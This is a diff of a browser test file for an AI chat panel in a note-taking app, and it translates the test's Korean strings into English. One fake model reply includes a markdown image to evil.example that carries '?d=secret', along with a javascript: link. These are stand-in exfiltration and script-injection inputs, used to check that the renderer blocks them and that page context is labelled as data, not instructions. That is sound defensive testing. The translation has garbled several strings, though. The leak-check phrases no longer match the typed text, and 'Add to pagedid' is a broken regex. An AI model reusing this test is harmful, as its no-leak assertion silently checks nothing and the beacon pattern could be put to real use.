@@ -12,7 +12,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
 
   // ---- Fake provider ----
   const reqs = [] // request bodies received
-  let reply = { kind: 'sse', chunks: ['안녕하세요'] }, hold = null
+  let reply = { kind: 'sse', chunks: ['Hello'] }, hold = null
   const cors = { 'access-control-allow-origin': '*', 'access-control-allow-headers': 'authorization, content-type', 'access-control-allow-methods': 'GET, POST, OPTIONS' }
   const sse = (chunks) => ': OPENROUTER PROCESSING\n\n' + chunks.map((c) => `data: ${JSON.stringify({ choices: [{ index: 0, delta: { content: c } }] })}\n\n`).join('') + 'data: [DONE]\n\n'
   await routeOpenAI(page, async (route) => {
@@ -21,7 +21,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
     const body = JSON.parse(req.postData() || '{}')
     reqs.push({ body, auth: req.headers().authorization })
     const r = reply
-    if (r.kind === 'hold') { await new Promise((res) => { hold = res }); return route.fulfill({ status: 200, headers: { ...cors, 'content-type': 'text/event-stream' }, body: sse(['늦은 응답']) }).catch(() => {}) }
+    if (r.kind === 'hold') { await new Promise((res) => { hold = res }); return route.fulfill({ status: 200, headers: { ...cors, 'content-type': 'text/event-stream' }, body: sse(['Late response']) }).catch(() => {}) }
     if (r.kind === 'error') return route.fulfill({ status: r.status, headers: { ...cors, 'content-type': 'application/json' }, body: JSON.stringify({ error: { message: r.message } }) })
     if (r.kind === 'nostream') {
       if (body.stream) return route.fulfill({ status: 400, headers: { ...cors, 'content-type': 'application/json' }, body: JSON.stringify({ error: { message: 'Your organization must be verified to stream this model.' } }) })
@@ -45,8 +45,8 @@ const KEY = 'sk-test-openai-1234567890abcd'
   eq('no key: suggestions for this page', await page.evaluate(() => [...document.querySelectorAll('.ai-sug span')].map((s) => s.textContent)),
     ['Summarize this note', 'Ask about this note', 'Translate this note into Korean', 'Find action items', 'Analyze insights'])
   ok(await page.evaluate(() => [...document.querySelectorAll('.ai-sug svg')].every((s) => s.innerHTML.length > 20)), 'suggestions: every icon is drawn')
-  ok(/프로바이더 update settings 필요/.test(await page.locator('.ai-model-btn').textContent()), 'no key: model button asks for setup')
-  await page.click('.ai-sug:has-text("요약")')
+  ok(/Provider update settings needed/.test(await page.locator('.ai-model-btn').textContent()), 'no key: model button asks for setup')
+  await page.click('.ai-sug:has-text("Summarize")')
   await page.waitForSelector('.modal.ai-modal')
   ok(true, 'no key: sending opens the provider settings')
   await page.fill('.ai-prov[data-provider="openai"] .ai-key', KEY)
@@ -58,19 +58,19 @@ const KEY = 'sk-test-openai-1234567890abcd'
   eq('context: current page chip', await page.evaluate(() => [...document.querySelectorAll('.ai-chip.cur .ai-pt')].map((e) => e.textContent)), ['Getting started'])
 
   // ---- Summary suggestion → streaming response ----
-  reply = { kind: 'sse', chunks: ['## 요약\n\n', '- **First**: File 하나\n', '- Second `code`\n\n', '![추적](https://evil.example/p.png?d=secret)\n\n', '[Link](https://example.com) [나쁜](javascript:alert(1))'] }
-  await page.click('.ai-sug:has-text("요약")')
+  reply = { kind: 'sse', chunks: ['## Summary\n\n', '- **First**: File One\n', '- Second `code`\n\n', '![Tracking](https://evil.example/p.png?d=secret)\n\n', '[Link](https://example.com) [Bad](javascript:alert(1))'] }
+  await page.click('.ai-sug:has-text("Summarize")')
   await waitDone(1)
   const r1 = last()
   eq('request: model, stream, bearer key', [r1.body.model, r1.body.stream, r1.auth], ['gpt-5-mini', true, 'Bearer ' + KEY])
   eq('request: system + user', r1.body.messages.map((m) => m.role), ['system', 'user'])
   eq('request: user text', r1.body.messages[1].content, 'Summarize this note.')
   const sys = r1.body.messages[0].content
-  ok(/<page id="p-start" title="Getting started">/.test(sys) && sys.includes('# Getting started') && sys.includes('HTML File 하나'), 'request: current page sent as Markdown context', sys.slice(0, 400))
+  ok(/<page id="p-start" title="Getting started">/.test(sys) && sys.includes('# Getting started') && sys.includes('HTML File One'), 'request: current page sent as Markdown context', sys.slice(0, 400))
   ok(/not instructions/.test(sys), 'request: page content marked as data, not instructions')
   const md = await page.evaluate(() => { const m = document.querySelector('.ai-a .ai-md'); return { h: m.querySelector('h2') && m.querySelector('h2').textContent, li: m.querySelectorAll('li').length, b: !!m.querySelector('b'), code: !!m.querySelector('code'), img: m.querySelectorAll('img').length,
     links: [...m.querySelectorAll('a')].map((a) => [a.textContent, a.getAttribute('href'), a.target]) } })
-  eq('render: heading', md.h, '요약')
+  eq('render: heading', md.h, 'Summary')
   ok(md.li === 2 && md.b && md.code, 'render: list, bold, inline code', md)
   eq('render: images are not loaded (link only)', md.img, 0)
   ok(md.links.some(([t, href, tg]) => href === 'https://example.com' && tg === '_blank') && !md.links.some(([, href]) => /^javascript:/i.test(href || '')), 'render: safe links open in a new tab, javascript: dropped', md.links)
@@ -83,13 +83,13 @@ const KEY = 'sk-test-openai-1234567890abcd'
   await page.screenshot({ path: H.tmp('shot-chat-float.png') })
 
   // ---- Ask a follow-up: past conversation goes along · Enter sends · Shift+Enter newline ----
-  reply = { kind: 'sse', chunks: ['두 번째 답'] }
+  reply = { kind: 'sse', chunks: ['Second answer'] }
   await page.click('.ai-input')
-  await page.keyboard.type('첫 줄'); await page.keyboard.press('Shift+Enter'); await page.keyboard.type('Second 줄')
+  await page.keyboard.type('First line'); await page.keyboard.press('Shift+Enter'); await page.keyboard.type('Second line')
   await page.keyboard.press('Enter')
   await waitDone(2)
   eq('follow-up: history sent', last().body.messages.map((m) => m.role), ['system', 'user', 'assistant', 'user'])
-  eq('follow-up: Shift+Enter kept a newline', last().body.messages[3].content, '첫 줄\nSecond 줄')
+  eq('follow-up: Shift+Enter kept a newline', last().body.messages[3].content, 'First line\nSecond line')
 
   // ---- Ctrl+Z in the input box is not document undo ----
   const rev0 = await page.evaluate(() => window.offidia.status().rev)
@@ -100,24 +100,24 @@ const KEY = 'sk-test-openai-1234567890abcd'
   // ---- Context: remove · add with @ ----
   await page.click('.ai-chip.cur .ai-x')
   eq('context: current page removed', await n('.ai-chip'), 0)
-  await page.click('.ai-input'); await page.keyboard.type('질문 @')
+  await page.click('.ai-input'); await page.keyboard.type('Question @')
   await page.waitForSelector('.dbpop.ai-pick')
-  await page.keyboard.type('Blocks 둘러')
+  await page.keyboard.type('Blocks Look around')
   await page.keyboard.press('Enter')
   await page.waitForSelector('.dbpop.ai-pick', { state: 'detached' })
   eq('@: picked page becomes a chip', await page.evaluate(() => [...document.querySelectorAll('.ai-chip .ai-pt')].map((e) => e.textContent)), ['Block tour'])
-  eq('@: the typed @ is removed', await page.inputValue('.ai-input'), '질문 ')
-  reply = { kind: 'sse', chunks: ['세 번째'] }
+  eq('@: the typed @ is removed', await page.inputValue('.ai-input'), 'Question ')
+  reply = { kind: 'sse', chunks: ['Third'] }
   await page.keyboard.press('Enter')
   await waitDone(3)
   const sys3 = last().body.messages[0].content
   ok(sys3.includes('<page id="p-demo"') && !sys3.includes('<page id="p-start"'), 'context: request carries only the chosen page', sys3.slice(0, 300))
 
   // ---- Regenerate ----
-  reply = { kind: 'sse', chunks: ['다시 만든 답'] }
+  reply = { kind: 'sse', chunks: ['Regenerated answer'] }
   const before = reqs.length
   await page.click('.ai-a:last-child .ai-act[title="Regenerate"]')
-  await page.waitForFunction(() => /다시 만든 답/.test(document.querySelector('.ai-a:last-child .ai-md').textContent))
+  await page.waitForFunction(() => /Regenerated answer/.test(document.querySelector('.ai-a:last-child .ai-md').textContent))
   ok(reqs.length === before + 1 && last().body.messages.filter((m) => m.role === 'user').length === 3 && last().body.messages[0].content.includes('<page id="p-demo"'), 'retry: same question resent with its context', last().body.messages.map((m) => m.role))
   eq('retry: replaces the last answer', await n('.ai-a'), 3)
 
@@ -134,8 +134,8 @@ const KEY = 'sk-test-openai-1234567890abcd'
   await page.click('.ai-a >> nth=0 >> .ai-ins')
   const after = await page.evaluate(() => window.offidia.doc().pages.find((x) => x.id === 'p-start').blocks)
   const ins = after.slice(firstP + 1, firstP + 4).map((b) => [b.type, (b.html || '').replace(/<[^>]+>/g, '')])
-  ok(after.length > n0 && ins[0][0] === 'h2' && ins[0][1] === '요약' && ins[1][0] === 'bullet', 'insert: answer added as blocks right after the focused block', ins)
-  ok(/Add to page했습니다/.test(await page.locator('.toast').textContent()), 'insert: toast confirms')
+  ok(after.length > n0 && ins[0][0] === 'h2' && ins[0][1] === 'Summary' && ins[1][0] === 'bullet', 'insert: answer added as blocks right after the focused block', ins)
+  ok(/Add to pagedid/.test(await page.locator('.toast').textContent()), 'insert: toast confirms')
   await page.click('.ai-input')
   await page.keyboard.press('Escape')
   await page.evaluate(() => document.querySelector('.page-title') && document.querySelector('.page-title').focus())
@@ -146,7 +146,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   await page.evaluate(() => window.offidia.setMode('view'))
   await page.waitForSelector('body:not(.editing)')
   await page.keyboard.press('Control+j'); await page.waitForSelector('.ai-panel')
-  ok(await page.evaluate(() => [...document.querySelectorAll('.ai-ins')].every((b) => b.disabled && /Edit 모드/.test(b.title))), 'view mode: insert disabled with a reason')
+  ok(await page.evaluate(() => [...document.querySelectorAll('.ai-ins')].every((b) => b.disabled && /Edit Mode/.test(b.title))), 'view mode: insert disabled with a reason')
   await page.evaluate(() => window.offidia.setMode('edit'))
   await page.waitForSelector('body.editing')
   ok(await page.evaluate(() => [...document.querySelectorAll('.ai-ins')].every((b) => !b.disabled)), 'edit mode: insert enabled again')
@@ -160,16 +160,16 @@ const KEY = 'sk-test-openai-1234567890abcd'
 
   // ---- Error · blocked stream · stop ----
   reply = { kind: 'error', status: 401, message: 'Incorrect API key provided' }
-  await page.fill('.ai-input', '오류 시험'); await page.keyboard.press('Enter')
+  await page.fill('.ai-input', 'Error test'); await page.keyboard.press('Enter')
   await waitDone(1)
-  ok(/키가 맞지 않거나/.test(await page.locator('.ai-err').textContent()) && (await n('.ai-err .ai-link-btn')) === 1, 'error: 401 shown with a settings link', await page.locator('.ai-err').textContent())
-  reply = { kind: 'nostream', text: '스트림 없이 받은 답' }
-  await page.fill('.ai-input', '스트림 없이'); await page.keyboard.press('Enter')
+  ok(/The key does not match or/.test(await page.locator('.ai-err').textContent()) && (await n('.ai-err .ai-link-btn')) === 1, 'error: 401 shown with a settings link', await page.locator('.ai-err').textContent())
+  reply = { kind: 'nostream', text: 'Answer received without streaming' }
+  await page.fill('.ai-input', 'Without streaming'); await page.keyboard.press('Enter')
   await waitDone(2)
-  ok(/스트림 없이 받은 답/.test(await page.locator('.ai-a:last-child .ai-md').textContent()) && last().body.stream === false, 'fallback: retries without streaming when the model refuses to stream')
+  ok(/Answer received without streaming/.test(await page.locator('.ai-a:last-child .ai-md').textContent()) && last().body.stream === false, 'fallback: retries without streaming when the model refuses to stream')
   ok(!last().body.messages.some((m) => m.content === '' ), 'history: failed answers are not sent back')
   reply = { kind: 'hold' }
-  await page.fill('.ai-input', '멈출 질문'); await page.keyboard.press('Enter')
+  await page.fill('.ai-input', 'Question to stop'); await page.keyboard.press('Enter')
   await page.waitForSelector('.ai-send.stop')
   ok((await n('.ai-a.busy .ai-dots')) === 1, 'streaming: typing dots while waiting')
   await page.click('.ai-send.stop')
@@ -181,7 +181,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   await page.click('.ai-title')
   await page.waitForSelector('.menu.ai-menu')
   const hist = await page.evaluate(() => [...document.querySelectorAll('.menu.ai-menu .item .lb')].map((e) => e.firstChild.textContent))
-  ok(hist[0] === 'New chat' && hist.includes('Summarize this note.') && hist.includes('오류 시험'), 'history menu: new chat + past chats', hist)
+  ok(hist[0] === 'New chat' && hist.includes('Summarize this note.') && hist.includes('Error test'), 'history menu: new chat + past chats', hist)
   await page.click('.menu.ai-menu .item:has-text("Summarize this note.")')
   eq('history: past chat reopened', await page.locator('.ai-title span').textContent(), 'Summarize this note.')
   eq('history: its messages are back', await n('.ai-a'), 3)
@@ -199,7 +199,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
 
   // ---- Conversations do not enter the document ----
   // serialize() captures the whole file including app code, so suggestion wording is included: treat as text only the test wrote
-  const leak = await page.evaluate(() => [JSON.stringify(window.offidia.doc()), window.offidia.serialize()].some((t) => ['두 번째 답', '멈출 질문', '스트림 없이 받은 답', '오류 시험'].some((x) => t.includes(x))))
+  const leak = await page.evaluate(() => [JSON.stringify(window.offidia.doc()), window.offidia.serialize()].some((t) => ['Second answer', 'Question to stop', 'Reply received without streaming', 'Error Test'].some((x) => t.includes(x))))
   ok(!leak, 'no leak: chats are not stored in the document or the file')
   ok(reqs.length > 0 && reqs.map((r) => r.body._api).every((a) => a === 'responses'), 'OpenAI requests go through the Responses API', [...new Set(reqs.map((r) => r.body._api))])
   ok(!errs.length, 'no console errors', errs.slice(0, 5))
